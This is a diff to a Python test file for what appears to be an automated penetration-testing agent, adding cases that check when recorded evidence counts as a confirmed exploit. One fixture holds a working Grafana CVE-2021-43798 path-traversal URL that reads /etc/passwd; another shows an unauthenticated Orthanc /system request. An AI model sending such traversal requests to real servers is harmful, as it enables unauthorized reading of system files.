@@ -447,6 +447,43 @@ def test_http_known_cve_allows_active_path_traversal_verification_and_stays_host
     }]
     assert synthesize_exploit_result(vuln, wrong_host, compact=False)["status"] != "EXPLOITED"
 
+    # Prefix-anchored known_cve (e.g. /public/plugins/ -> /public/plugins/alertlist/../../../../etc/passwd) must confirm
+    grafana_vuln = {
+        "id": "VULN-010",
+        "device_ip": "192.168.100.13",
+        "port": 3000,
+        "protocol": "tcp",
+        "service": "http",
+        "type": "known_cve",
+        "endpoint": "/public/plugins/",
+        "cve_ids": ["CVE-2021-43798"],
+    }
+    grafana_rec = [{
+        "tool": "curl_headers",
+        "evidence_ref": "tc-3",
+        "args": {"url": "http://192.168.100.13:3000/public/plugins/alertlist/..%2f..%2f..%2f..%2fetc%2fpasswd"},
+        "result": json.dumps({"stdout": "HTTP/1.1 200 OK\n\nroot:x:0:0:root:/root:/bin/bash\n", "return_code": 0}),
+    }]
+    assert synthesize_exploit_result(grafana_vuln, grafana_rec, compact=False)["status"] == "EXPLOITED"
+
+    # Compound HTTP service label (e.g. "orthanc-http") with root endpoint '/' and unauthenticated /system proof must confirm
+    orthanc_vuln = {
+        "id": "VULN-005",
+        "device_ip": "192.168.100.11",
+        "port": 8042,
+        "protocol": "tcp",
+        "service": "orthanc-http",
+        "type": "no_auth",
+        "endpoint": "/",
+    }
+    orthanc_rec = [{
+        "tool": "http_request",
+        "evidence_ref": "tc-4",
+        "args": {"url": "http://192.168.100.11:8042/system", "method": "GET"},
+        "result": json.dumps({"status_code": 200, "body": '{"Name": "Orthanc", "Version": "1.12.4"}'}),
+    }]
+    assert synthesize_exploit_result(orthanc_vuln, orthanc_rec, compact=False)["status"] == "EXPLOITED"
+
 
 def test_ssh_fast_path_refutation_recovers_after_retried_connection_reset():
     from src.agent.evidence.credentials import SSH_WEAK_CREDENTIALS
